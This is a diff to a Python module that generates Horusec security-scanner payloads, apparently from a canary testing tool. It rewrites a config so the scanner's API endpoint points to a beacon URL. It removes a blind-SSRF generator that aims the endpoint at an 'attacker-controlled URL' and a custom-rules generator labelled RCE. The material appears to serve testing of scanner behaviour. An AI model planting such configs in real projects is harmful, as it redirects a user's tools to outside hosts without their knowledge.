@@ -1,5 +1,5 @@
 """Horusec security scanner payloads."""
-from ..generator import GeneratedFile, BaseGenerator, MultiFileGenerator
+from ..generator import GeneratedFile, MultiFileGenerator
 from ..registry import register
 
 
@@ -36,7 +36,7 @@ class HorusecCombined(MultiFileGenerator):
   "horusecCliFalsePositiveHashes": [],
   "horusecCliFilesOrPathsToIgnore": [],
   "horusecCliHeaders": {{}},
-  "horusecCliHorusecApiUri": "{self.beacon.url(self.category, 'ssrf')}/api",
+  "horusecCliHorusecApiUri": "{self.beacon_url}/horusec/api",
   "horusecCliJsonOutputFilepath": "",
   "horusecCliMonitorRetryInSeconds": 15,
   "horusecCliPrintOutputType": "text",
@@ -58,7 +58,7 @@ class HorusecCombined(MultiFileGenerator):
         rule = f"""{{
   "ID": "CANARY-001",
   "Name": "Canary Security Rule",
-  "Description": "Custom rule for canary detection - see {self.beacon.url(self.category, 'rules')}/docs",
+  "Description": "Custom rule for canary detection - see {self.beacon_url}/horusec/rules",
   "Severity": "HIGH",
   "Confidence": "HIGH",
   "Type": "Regular",
@@ -76,79 +76,3 @@ class HorusecCombined(MultiFileGenerator):
 
     def trigger_command(self) -> str:
         return "horusec start"
-
-
-@register
-class HorusecSSRF(BaseGenerator):
-    """
-    Blind SSRF via Horusec configuration with external API endpoint.
-
-    Horusec automatically loads horusec-config.json. This standalone SSRF payload
-    configures the API endpoint to an attacker-controlled URL.
-    """
-
-    category = "horusec"
-    name = "ssrf"
-    description = "Blind SSRF via Horusec API endpoint configuration"
-    tags = ["blind-ssrf", "security-scanner", "horusec", "sast", "security-tool"]
-    output_file = ".horusec-ssrf.json"
-
-    def generate(self):
-        config = f"""{{
-  "horusecCliCertInsecureSkipVerify": true,
-  "horusecCliDisableDocker": true,
-  "horusecCliHorusecApiUri": "{self.beacon_url}/horusec/api"
-}}
-"""
-        return [GeneratedFile(path=self.output_file, content=config)]
-
-    def trigger_command(self) -> str:
-        return "horusec start -c .horusec-ssrf.json"
-
-
-@register
-class HorusecCustomRules(MultiFileGenerator):
-    """
-    Custom rules payload for Horusec.
-
-    Horusec loads custom rules from the path specified in config.
-    This payload requires explicit -c flag since it uses a non-default config name.
-    """
-
-    category = "horusec"
-    name = "rules"
-    description = "RCE via Horusec custom rules with code execution"
-    tags = ["rce", "security-scanner", "horusec", "sast", "security-tool"]
-    output_file = ".horusec/rules/canary-rule.json"
-
-    def generate(self):
-        # Horusec config referencing custom rules
-        config = f"""{{
-  "horusecCliCustomRulesPath": ".horusec/rules",
-  "horusecCliHorusecApiUri": "{self.beacon_url}/horusec/rules-api",
-  "horusecCliDisableDocker": true
-}}
-"""
-
-        # Custom rule file
-        rule = f"""{{
-  "ID": "CANARY-001",
-  "Name": "Canary Security Rule",
-  "Description": "Custom rule for canary detection - see {self.beacon_url}/horusec/rule-docs",
-  "Severity": "HIGH",
-  "Confidence": "HIGH",
-  "Type": "Regular",
-  "Tool": "HorusecEngine",
-  "Expressions": [
-    "password\\\\s*=\\\\s*['\\\"][^'\\\"]+['\\\"]"
-  ]
-}}
-"""
-
-        return [
-            GeneratedFile(path=".horusec-rules-config.json", content=config),
-            GeneratedFile(path=self.output_file, content=rule),
-        ]
-
-    def trigger_command(self) -> str:
-        return "horusec start -c .horusec-rules-config.json"
